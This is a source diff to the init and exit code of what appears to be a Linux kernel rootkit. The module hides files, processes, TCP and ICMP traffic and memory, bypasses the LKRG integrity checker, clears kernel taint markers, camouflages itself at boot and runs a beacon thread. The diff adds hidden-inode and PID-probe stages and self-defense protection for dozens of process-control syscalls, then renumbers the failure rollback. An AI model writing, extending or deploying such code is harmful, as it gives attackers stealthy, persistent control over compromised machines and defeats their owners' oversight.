@@ -1,4 +1,5 @@
 #include "include/core.h"
+#include "include/hidden_inodes.h"
 #include "include/reset_tainted.h"
 #include "include/hiding_directory.h"
 #include "include/hiding_stat.h"
@@ -16,6 +17,7 @@
 #include "include/task.h"
 #include "include/lkrg_bypass.h"
 #include "include/sysrq_hook.h"
+#include "include/pid_probes.h"
 #include "include/selfdefense.h"
 #include "include/mem_hide.h"
 #include "include/hiding_notify.h"
@@ -73,6 +75,57 @@ static void sd_snapshot_all(void)
     sd_protect_symbol("__x64_sys_sched_rr_get_interval");
     sd_protect_symbol("__x64_sys_sysinfo");
     sd_protect_symbol("__x64_sys_pidfd_open");
+    sd_protect_symbol("__x64_sys_tkill");
+    sd_protect_symbol("__x64_sys_tgkill");
+    sd_protect_symbol("__x64_sys_rt_sigqueueinfo");
+    sd_protect_symbol("__x64_sys_rt_tgsigqueueinfo");
+    sd_protect_symbol("__x64_sys_prlimit64");
+    sd_protect_symbol("__x64_sys_setpriority");
+    sd_protect_symbol("__x64_sys_sched_setaffinity");
+    sd_protect_symbol("__x64_sys_sched_setscheduler");
+    sd_protect_symbol("__x64_sys_sched_setparam");
+    sd_protect_symbol("__x64_sys_sched_setattr");
+    sd_protect_symbol("__x64_sys_setpgid");
+    sd_protect_symbol("__x64_sys_ptrace");
+    sd_protect_symbol("__x64_sys_process_vm_readv");
+    sd_protect_symbol("__x64_sys_process_vm_writev");
+    sd_protect_symbol("__x64_sys_kcmp");
+    sd_protect_symbol("__x64_sys_migrate_pages");
+    sd_protect_symbol("__x64_sys_move_pages");
+    sd_protect_symbol("__ia32_sys_kill");
+    sd_protect_symbol("__ia32_sys_getpgid");
+    sd_protect_symbol("__ia32_sys_getpgrp");
+    sd_protect_symbol("__ia32_sys_getsid");
+    sd_protect_symbol("__ia32_sys_pidfd_open");
+    sd_protect_symbol("__ia32_sys_sched_getaffinity");
+    sd_protect_symbol("__ia32_sys_sched_getparam");
+    sd_protect_symbol("__ia32_sys_sched_getscheduler");
+    sd_protect_symbol("__ia32_sys_sched_rr_get_interval");
+    sd_protect_symbol("__ia32_sys_sysinfo");
+    sd_protect_symbol("__ia32_sys_tkill");
+    sd_protect_symbol("__ia32_sys_tgkill");
+    sd_protect_symbol("__ia32_sys_rt_sigqueueinfo");
+    sd_protect_symbol("__ia32_sys_rt_tgsigqueueinfo");
+    sd_protect_symbol("__ia32_sys_prlimit64");
+    sd_protect_symbol("__ia32_sys_setpriority");
+    sd_protect_symbol("__ia32_sys_sched_setaffinity");
+    sd_protect_symbol("__ia32_sys_sched_setscheduler");
+    sd_protect_symbol("__ia32_sys_sched_setparam");
+    sd_protect_symbol("__ia32_sys_sched_setattr");
+    sd_protect_symbol("__ia32_sys_setpgid");
+    sd_protect_symbol("__ia32_sys_ptrace");
+    sd_protect_symbol("__ia32_sys_process_vm_readv");
+    sd_protect_symbol("__ia32_sys_process_vm_writev");
+    sd_protect_symbol("__ia32_sys_kcmp");
+    sd_protect_symbol("__ia32_sys_migrate_pages");
+    sd_protect_symbol("__ia32_sys_move_pages");
+    sd_protect_symbol("__ia32_compat_sys_ptrace");
+    sd_protect_symbol("__ia32_compat_sys_rt_sigqueueinfo");
+    sd_protect_symbol("__ia32_compat_sys_rt_tgsigqueueinfo");
+    sd_protect_symbol("__ia32_compat_sys_sched_getaffinity");
+    sd_protect_symbol("__ia32_sys_sched_rr_get_interval_time32");
+    sd_protect_symbol("__ia32_compat_sys_sched_setaffinity");
+    sd_protect_symbol("__ia32_compat_sys_sysinfo");
 
     sd_protect_symbol("tcp4_seq_show");
     sd_protect_symbol("tcp6_seq_show");
@@ -128,7 +181,7 @@ static void sd_snapshot_all(void)
  * itself is accumulated as before (any failing step still fails the load);
  * the addition is the rollback. Keep this unwinding block in sync with
  * nch_exit(). */
-#define NCH_STAGE_MAX 21
+#define NCH_STAGE_MAX 22
 
 static int __init nch_init(void)
 {
@@ -181,6 +234,8 @@ static int __init nch_init(void)
     stage = 4;
 #ifndef CORE_MIN
     ret |= hiding_open_init();
+    if (ret) goto fail;
+    ret |= nch_hidden_ino_init();
     if (ret) goto fail;
 #endif
     stage = 5;
@@ -273,6 +328,11 @@ static int __init nch_init(void)
     ret |= sysrq_hook_init();
     if (ret) goto fail;
 #endif
+    stage = 22;
+#ifndef CORE_MIN
+    ret |= pid_probes_init();
+    if (ret) goto fail;
+#endif
     stage = NCH_STAGE_MAX;
 
     /* R8 fix: set nch_mod_kobj NOW so hook_kobject_uevent_env suppresses
@@ -293,6 +353,8 @@ static int __init nch_init(void)
 fail:
     pr_warn("net: init err (%d/%d)\n", stage, ret);
 #ifndef CORE_MIN
+    if (stage >= 22)
+        pid_probes_exit();
     if (stage >= 21)
         sysrq_hook_exit();
 #endif
@@ -300,59 +362,59 @@ fail:
     beacon_exit();
 
 #ifndef CORE_MIN
-    if (stage >= 20)
+    if (stage >= 19)
         hiding_notify_exit();
 #endif
 #ifndef MEMHIDE_OFF
-    if (stage >= 19)
+    if (stage >= 18)
         mem_hide_exit();
 #endif
 #ifndef CORE_MIN
-    if (stage >= 18)
-        taskstats_hook_exit();
     if (stage >= 17)
-        hooking_audit_exit();
+        taskstats_hook_exit();
     if (stage >= 16)
-        trace_pid_cleanup();
+        hooking_audit_exit();
     if (stage >= 15)
-        hiding_icmp_exit();
+        trace_pid_cleanup();
     if (stage >= 14)
-        bpf_hook_exit();
+        hiding_icmp_exit();
     if (stage >= 13)
-        hiding_readlink_exit();
+        bpf_hook_exit();
     if (stage >= 12)
-        hiding_chdir_exit();
+        hiding_readlink_exit();
     if (stage >= 11)
+        hiding_chdir_exit();
+    if (stage >= 10)
         hooks_write_exit();
 #endif
 #ifndef CTD_OFF
-    if (stage >= 10)
+    if (stage >= 9)
         clear_taint_dmesg_exit();
 #endif
 #ifndef CORE_MIN
 #ifndef HIDTCP_OFF
-    if (stage >= 9)
+    if (stage >= 8)
         hiding_tcp_exit();
 #endif
 #endif
 #ifndef CORE_MIN
 #ifndef HIDSTAT_OFF
-    if (stage >= 8)
+    if (stage >= 7)
         hiding_stat_exit();
 #endif
 #endif
 #ifndef CORE_MIN
-    if (stage >= 7)
-        hiding_directory_exit();
     if (stage >= 6)
-        boot_camouflage_exit();
+        hiding_directory_exit();
     if (stage >= 5)
-        hiding_open_exit();
+        boot_camouflage_exit();
     if (stage >= 4)
+        hiding_open_exit();
+    if (stage >= 3)
         reset_tainted_exit();
 #endif
 #ifndef SELFDEF_OFF
-    if (stage >= 3)
+    if (stage >= 2)
         selfdefense_exit();
 # if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
     else if (stage >= 1)
@@ -360,7 +422,7 @@ fail:
 # endif
 #endif
 #ifndef LKRG_OFF
-    if (stage >= 2)
+    if (stage >= 1)
         lkrg_bypass_exit();
 #endif
     return ret;
@@ -386,6 +448,7 @@ static void __exit nch_exit(void)
     mem_hide_exit();
 #endif
 #ifndef CORE_MIN
+    pid_probes_exit();
     sysrq_hook_exit();
 #endif
     /* Beacon: stop kthread first so it doesn't fire during teardown */
@@ -439,6 +502,7 @@ static void __exit nch_exit(void)
 #endif
 #ifndef CORE_MIN
     hiding_open_exit();
+    nch_hidden_ino_exit();
 #endif
 #ifndef CORE_MIN
     reset_tainted_exit();
